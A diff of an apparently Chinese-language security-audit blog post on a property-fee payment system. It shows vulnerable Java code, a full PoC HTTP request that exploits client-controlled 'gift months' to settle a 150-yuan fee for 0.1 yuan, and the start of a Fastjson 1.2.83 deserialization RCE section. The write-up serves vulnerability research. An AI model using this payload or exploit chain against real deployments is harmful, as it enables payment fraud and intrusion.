+<p><img src="/images/audit-88.png" alt="computeFeesDiscount跟踪1"></p>
+<p><img src="/images/audit-89.png" alt="computeFeesDiscount跟踪2"></p>
+<p><img src="/images/audit-90.png" alt="computeFeesDiscount跟踪3"></p>
+<p><img src="/images/audit-91.png" alt="computeFeesDiscount跟踪4"></p>
 <hr>
 <h3 id="7-2-单笔缴费赠送月份篡改漏洞"><a href="#7-2-单笔缴费赠送月份篡改漏洞" class="headerlink" title="7.2 单笔缴费赠送月份篡改漏洞"></a>7.2 单笔缴费赠送月份篡改漏洞</h3><p>测试单笔缴费接口 <code>POST /app/fee.payFee</code>（入口页面 <code>http://localhost:3000/#/views/fee/listCarFee</code>）：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-92.png" alt="单笔缴费页面"></p>
+<p><img src="/images/audit-92.png" alt="单笔缴费页面"></p>
 <p>跟进 <code>com.target.fee.cmd.fee.PayFeeCmd#doCmd</code>，发现其通过 <code>hasDiscount</code> 计算赠送金额 <code>giftAmount</code> 后从欠款总额中扣减：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 判断并计算折扣/赠送规则</span></span><br><span class="line">hasDiscount(paramObj, payFeePo, payFeeDetailPo, feeInfo);</span><br><span class="line"></span><br><span class="line"><span class="type">BigDecimal</span> <span class="variable">giftAmount</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">BigDecimal</span>(payFeeDetailPo.getGiftAmount());</span><br><span class="line"></span><br><span class="line"><span class="type">BigDecimal</span> <span class="variable">oweAmount</span> <span class="operator">=</span> receivableAmount</span><br><span class="line">        .subtract(receivedAmount)     <span class="comment">// 前端传入实收金额（feeReceivedAmount）</span></span><br><span class="line">        .subtract(acctAmount)         <span class="comment">// 预存账户抵扣金额</span></span><br><span class="line">        .subtract(discountAmount)     <span class="comment">// 前端传入折扣金额（discountPrice）</span></span><br><span class="line">        .subtract(deductionAmount)    <span class="comment">// 前端传入减免金额（discountPrice）</span></span><br><span class="line">        .subtract(giftAmount);        <span class="comment">// 由 hasDiscount 计算得出的赠送金额</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (oweAmount.doubleValue() &gt; <span class="number">0</span>) &#123;</span><br><span class="line">    payFeePo.setState(FeeDto.STATE_DOING);</span><br><span class="line">    payFeePo.setOweAmount(oweAmount.doubleValue() + <span class="string">&quot;&quot;</span>);</span><br><span class="line">&#125;</span><br><span class="line">flag = payFeeV1InnerServiceSMOImpl.updatePayFee(payFeePo);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-93.png" alt="PayFeeCmd计算欠款逻辑"></p>
+<p><img src="/images/audit-93.png" alt="PayFeeCmd计算欠款逻辑"></p>
 <p>深入 <code>com.target.fee.cmd.fee.PayFeeCmd#hasDiscount</code>，发现只要前端请求体满足以下条件，后端就会<strong>直接读取前端可控的 <code>specValue</code>（赠送月数）乘以月单价 <code>feePrice</code> 生成巨额赠送金额</strong>：</p>
 <ol>
 <li>请求体包含 <code>selectDiscount</code> 数组且非空；</li>
@@ -723,14 +723,14 @@
 </ol>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">if</span> (!<span class="string">&quot;102020008&quot;</span>.equals(paramJson.getString(<span class="string">&quot;ruleId&quot;</span>))) &#123; <span class="comment">// 赠送规则</span></span><br><span class="line">    <span class="keyword">continue</span>;</span><br><span class="line">&#125;</span><br><span class="line"><span class="keyword">if</span> (!<span class="string">&quot;89002020980015&quot;</span>.equals(paramIn.getString(<span class="string">&quot;specId&quot;</span>))) &#123; <span class="comment">// 赠送月份</span></span><br><span class="line">    <span class="keyword">continue</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 直接使用前端传入的赠送月数（specValue）乘以月单价计算赠送金额</span></span><br><span class="line"><span class="type">String</span> <span class="variable">specValue</span> <span class="operator">=</span> paramIn.getString(<span class="string">&quot;specValue&quot;</span>);</span><br><span class="line">value = value.add(<span class="keyword">new</span> <span class="title class_">BigDecimal</span>(specValue).multiply(<span class="keyword">new</span> <span class="title class_">BigDecimal</span>(feePriceMap.get(<span class="string">&quot;feePrice&quot;</span>).toString())));</span><br><span class="line">payFeeDetailPo.setGiftAmount(value.doubleValue() + <span class="string">&quot;&quot;</span>);</span><br><span class="line"></span><br><span class="line"><span class="comment">// 写入优惠明细（需在请求体中补充 detailId 参数）</span></span><br><span class="line">addPayFeeDetailDiscount(paramObj, param, payFeeDetailPo);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-94.png" alt="hasDiscount漏洞代码"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-95.png" alt="addPayFeeDetailDiscount明细保存"></p>
+<p><img src="/images/audit-94.png" alt="hasDiscount漏洞代码"></p>
+<p><img src="/images/audit-95.png" alt="addPayFeeDetailDiscount明细保存"></p>
 <p>构造恶意优惠参数后，<code>oweAmount</code> 被抵扣为负数，原本 <code>150</code> 元的物业费仅需支付 <code>0.1</code> 元即可完成销账：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-96.png" alt="oweAmount计算为负数"></p>
+<p><img src="/images/audit-96.png" alt="oweAmount计算为负数"></p>
 <p><strong>漏洞复现 PoC：</strong></p>
 <figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/app/fee.payFee</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>localhost:3000</span><br><span class="line"><span class="attribute">Content-Length</span><span class="punctuation">: </span>3418</span><br><span class="line"><span class="attribute">Authorization</span><span class="punctuation">: </span>Bearer &lt;VALID_TOKEN&gt;</span><br><span class="line"><span class="attribute">TRANSACTION-ID</span><span class="punctuation">: </span>7ab87aef-79d5-438c-838d-40bf9e7fde68</span><br><span class="line"><span class="attribute">REQ-TIME</span><span class="punctuation">: </span>20261209093606</span><br><span class="line"><span class="attribute">user-id</span><span class="punctuation">: </span>-1</span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>application/json</span><br><span class="line"><span class="attribute">app-id</span><span class="punctuation">: </span>8000418004</span><br><span class="line"></span><br><span class="line"><span class="language-prolog">&#123;<span class="string">&quot;totalDiscountMoney&quot;</span>:<span class="number">0</span>,<span class="string">&quot;totalUserAmount&quot;</span>:<span class="number">0</span>,<span class="string">&quot;qrCodeUrl&quot;</span>:null,<span class="string">&quot;payType&quot;</span>:<span class="string">&quot;common&quot;</span>,<span class="string">&quot;transforAmount&quot;</span>:<span class="number">0</span>,<span class="string">&quot;transforPreFees&quot;</span>:[],<span class="string">&quot;ruleId&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;feeReceivedAmount&quot;</span>:<span class="string">&quot;0.1&quot;</span>,<span class="string">&quot;rules&quot;</span>:[],<span class="string">&quot;feeId&quot;</span>:<span class="string">&quot;90744C0457437E2CBC176D&quot;</span>,<span class="string">&quot;detailId&quot;</span>:<span class="string">&quot;1&quot;</span>,<span class="string">&quot;feeName&quot;</span>:<span class="string">&quot;物业费&quot;</span>,<span class="string">&quot;feeTypeCdName&quot;</span>:<span class="string">&quot;物业费&quot;</span>,<span class="string">&quot;primeRate&quot;</span>:<span class="string">&quot;3&quot;</span>,<span class="string">&quot;startTime&quot;</span>:<span class="string">&quot;2026-02-01 00:00:00&quot;</span>,<span class="string">&quot;endTime&quot;</span>:<span class="string">&quot;2026-02-28 23:59:59&quot;</span>,<span class="string">&quot;cycles&quot;</span>:<span class="string">&quot;1&quot;</span>,<span class="string">&quot;totalFeePrice&quot;</span>:<span class="number">149.9</span>,<span class="string">&quot;receivedAmount&quot;</span>:<span class="string">&quot;0.1&quot;</span>,<span class="string">&quot;orgReceivedAmount&quot;</span>:<span class="number">149.9</span>,<span class="string">&quot;communityId&quot;</span>:<span class="string">&quot;701026102800000000000001&quot;</span>,<span class="string">&quot;payerObjName&quot;</span>:<span class="string">&quot;1-1-1001&quot;</span>,<span class="string">&quot;payerObjId&quot;</span>:<span class="string">&quot;751026102800000000000001&quot;</span>,<span class="string">&quot;payerObjType&quot;</span>:<span class="string">&quot;3333&quot;</span>,<span class="string">&quot;remark&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;builtUpArea&quot;</span>:<span class="number">0</span>,<span class="string">&quot;squarePrice&quot;</span>:<span class="string">&quot;1.5&quot;</span>,<span class="string">&quot;additionalAmount&quot;</span>:<span class="string">&quot;0.0&quot;</span>,<span class="string">&quot;receiptId&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;showEndTime&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;preFees&quot;</span>:[],<span class="string">&quot;integralAmount&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;cashAmount&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;couponAmount&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;selectDiscount&quot;</span>:[&#123;<span class="string">&quot;discountId&quot;</span>:<span class="string">&quot;1&quot;</span>,<span class="string">&quot;discountPrice&quot;</span>:<span class="string">&quot;1&quot;</span>,<span class="string">&quot;ruleId&quot;</span>:<span class="string">&quot;102020008&quot;</span>,<span class="string">&quot;feeDiscountSpecs&quot;</span>:[&#123;<span class="string">&quot;specId&quot;</span>:<span class="string">&quot;89002020980015&quot;</span>,<span class="string">&quot;specValue&quot;</span>:<span class="string">&quot;12&quot;</span>&#125;]&#125;],<span class="string">&quot;scale&quot;</span>:<span class="string">&quot;1&quot;</span>,<span class="string">&quot;decimalPlace&quot;</span>:<span class="string">&quot;2&quot;</span>,<span class="string">&quot;receivedAmountSwitch&quot;</span>:<span class="string">&quot;1&quot;</span>,<span class="string">&quot;createTime&quot;</span>:<span class="string">&quot;2026-12-09 09:35:37&quot;</span>,<span class="string">&quot;viewPreFeeAmount&quot;</span>:<span class="number">0</span>,<span class="string">&quot;deductionAmount&quot;</span>:<span class="number">0</span>,<span class="string">&quot;redepositAmount&quot;</span>:<span class="number">0</span>,<span class="string">&quot;selectPreFees&quot;</span>:[],<span class="string">&quot;authCode&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;orderId&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;offlinePayFeeSwitch&quot;</span>:<span class="string">&quot;1&quot;</span>,<span class="string">&quot;flag&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;custEndTime&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;configId&quot;</span>:<span class="string">&quot;921026102800000000000001&quot;</span>,<span class="string">&quot;roomName&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;sign&quot;</span>:<span class="number">1</span>,<span class="string">&quot;integralQuantity&quot;</span>:<span class="number">0</span>,<span class="string">&quot;primeFile&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="string">&quot;ruleAmount&quot;</span>:<span class="number">0</span>,<span class="string">&quot;bId&quot;</span>:<span class="string">&quot;-1&quot;</span>,<span class="string">&quot;batchId&quot;</span>:<span class="string">&quot;121026102800000000000001&quot;</span>,<span class="string">&quot;billType&quot;</span>:<span class="string">&quot;002&quot;</span>,<span class="string">&quot;billTypeName&quot;</span>:<span class="string">&quot;每月1日&quot;</span>,<span class="string">&quot;computingFormula&quot;</span>:<span class="string">&quot;1001&quot;</span>,<span class="string">&quot;configEndTime&quot;</span>:<span class="string">&quot;2026-12-31 23:59:59&quot;</span>,<span class="string">&quot;configStartTime&quot;</span>:<span class="string">&quot;2026-01-01 00:00:00&quot;</span>,<span class="string">&quot;count&quot;</span>:<span class="number">0</span>,<span class="string">&quot;deductFrom&quot;</span>:<span class="string">&quot;Y&quot;</span>,<span class="string">&quot;feeAttrDtos&quot;</span>:[&#123;<span class="string">&quot;attrId&quot;</span>:<span class="string">&quot;118DBFB18F7688D59B6BF8&quot;</span>,<span class="string">&quot;communityId&quot;</span>:<span class="string">&quot;701026102800000000000001&quot;</span>,<span class="string">&quot;feeId&quot;</span>:<span class="string">&quot;90744C0457437E2CBC176D&quot;</span>,<span class="string">&quot;page&quot;</span>:-<span class="number">1</span>,<span class="string">&quot;records&quot;</span>:<span class="number">0</span>,<span class="string">&quot;row&quot;</span>:<span class="number">0</span>,<span class="string">&quot;specCd&quot;</span>:<span class="string">&quot;390008&quot;</span>,<span class="string">&quot;specCdName&quot;</span>:<span class="string">&quot;业主名称&quot;</span>,<span class="string">&quot;statusCd&quot;</span>:<span class="string">&quot;0&quot;</span>,<span class="string">&quot;total&quot;</span>:<span class="number">0</span>,<span class="string">&quot;value&quot;</span>:<span class="string">&quot;HC演示业主&quot;</span>&#125;],<span class="string">&quot;feeFlag&quot;</span>:<span class="string">&quot;2006012&quot;</span>,<span class="string">&quot;feeFlagName&quot;</span>:<span class="string">&quot;一次性费用&quot;</span>,<span class="string">&quot;feePrice&quot;</span>:<span class="number">149.9</span>,<span class="string">&quot;feeTime&quot;</span>:<span class="string">&quot;2026-02-01 00:00:00&quot;</span>,<span class="string">&quot;feeTotalPrice&quot;</span>:<span class="number">149.9</span>,<span class="string">&quot;feeTypeCd&quot;</span>:<span class="string">&quot;888800010001&quot;</span>,<span class="string">&quot;ftId&quot;</span>:<span class="string">&quot;101026102800000000000001&quot;</span>,<span class="string">&quot;ftName&quot;</span>:<span class="string">&quot;物业费&quot;</span>,<span class="string">&quot;incomeObjId&quot;</span>:<span class="string">&quot;401026102800000000000001&quot;</span>,<span class="string">&quot;isDefault&quot;</span>:<span class="string">&quot;F&quot;</span>,<span class="string">&quot;oweAmount&quot;</span>:<span class="string">&quot;149.9000&quot;</span>,<span class="string">&quot;oweFee&quot;</span>:<span class="number">0</span>,<span class="string">&quot;ownerId&quot;</span>:<span class="string">&quot;771026102800000000000001&quot;</span>,<span class="string">&quot;ownerName&quot;</span>:<span class="string">&quot;HC演示业主&quot;</span>,<span class="string">&quot;page&quot;</span>:-<span class="number">1</span>,<span class="string">&quot;payOnline&quot;</span>:<span class="string">&quot;Y&quot;</span>,<span class="string">&quot;paymentCd&quot;</span>:<span class="string">&quot;1200&quot;</span>,<span class="string">&quot;paymentCycle&quot;</span>:<span class="string">&quot;1&quot;</span>,<span class="string">&quot;receivableAmount&quot;</span>:<span class="string">&quot;150.0000&quot;</span>,<span class="string">&quot;records&quot;</span>:<span class="number">0</span>,<span class="string">&quot;row&quot;</span>:<span class="number">0</span>,<span class="string">&quot;state&quot;</span>:<span class="string">&quot;2008001&quot;</span>,<span class="string">&quot;stateName&quot;</span>:<span class="string">&quot;有效&quot;</span>,<span class="string">&quot;statusCd&quot;</span>:<span class="string">&quot;0&quot;</span>,<span class="string">&quot;total&quot;</span>:<span class="number">0</span>,<span class="string">&quot;units&quot;</span>:<span class="string">&quot;元&quot;</span>,<span class="string">&quot;userId&quot;</span>:<span class="string">&quot;-1&quot;</span>,<span class="string">&quot;val&quot;</span>:<span class="string">&quot;1&quot;</span>&#125;</span></span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-97.png" alt="单笔缴费0.1元支付成功"></p>
+<p><img src="/images/audit-97.png" alt="单笔缴费0.1元支付成功"></p>
 <hr>
 <h2 id="八、-Fastjson-1-2-83-反序列化命令执行漏洞（RCE）"><a href="#八、-Fastjson-1-2-83-反序列化命令执行漏洞（RCE）" class="headerlink" title="八、 Fastjson 1.2.83 反序列化命令执行漏洞（RCE）"></a>八、 Fastjson 1.2.83 反序列化命令执行漏洞（RCE）</h2><h3 id="8-1-漏洞背景与利用前提"><a href="#8-1-漏洞背景与利用前提" class="headerlink" title="8.1 漏洞背景与利用前提"></a>8.1 漏洞背景与利用前提</h3><p>根目录 <code>pom.xml</code> 中 fastjson 版本为 <strong>1.2.83</strong>，处于该绕过方式的影响范围（1.2.68 ~ 1.2.83，且默认 <code>autoTypeSupport=false</code> 也无法幸免）；同时项目通过 <code>springboot</code> 模块以 <strong>Spring Boot FatJar</strong> 方式部署，满足该漏洞的利用前提。</p>
 <p>先交代利用时机：利用链中 <code>JarURLConnection</code> 会把远程 jar 下载到 <code>/tmp/jar_cache*.tmp</code>，打开后立即删除磁盘文件但保持 fd 打开。当返回的流非 null，即代表 JVM 已成功下载远程 jar 并读出了 <code>.class</code> 字节流——<strong>这一刻”缓存”已经在 OS 层形成</strong>。</p>
